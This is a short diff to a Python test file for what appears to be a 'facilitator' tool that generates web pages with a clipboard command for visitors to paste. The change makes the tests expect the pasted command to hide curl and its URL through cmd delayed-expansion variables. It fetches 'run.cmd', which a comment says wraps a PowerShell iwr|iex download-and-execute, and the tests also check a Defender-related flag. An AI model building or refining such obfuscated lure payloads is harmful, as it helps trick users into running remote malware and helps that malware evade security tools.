@@ -1080,11 +1080,13 @@ class FacilitatorTests(unittest.TestCase):
                     self.assertTrue(data['ok'])
                     self.assertTrue(data['flags']['defender'])
                     self.assertTrue(data['launch']['within_budget'])
-                    # Clipboard becomes curl + run.cmd
+                    # Clipboard uses delayed expansion to hide curl+URL
                     html = (root / 'index.html').read_text()
-                    self.assertIn('cmd /c curl', html)
+                    self.assertIn('cmd /v:on /c', html)
+                    self.assertIn('set d=curl', html)
+                    self.assertIn('!d!', html)
+                    self.assertIn('!u!', html)
                     self.assertIn('run.cmd', html)
-                    self.assertIn('r.cmd', html)
                     self.assertNotIn('powershell -w hidden', html)
                     self.assertNotIn('cscript', html)
                     # run.cmd wraps powershell iwr|iex
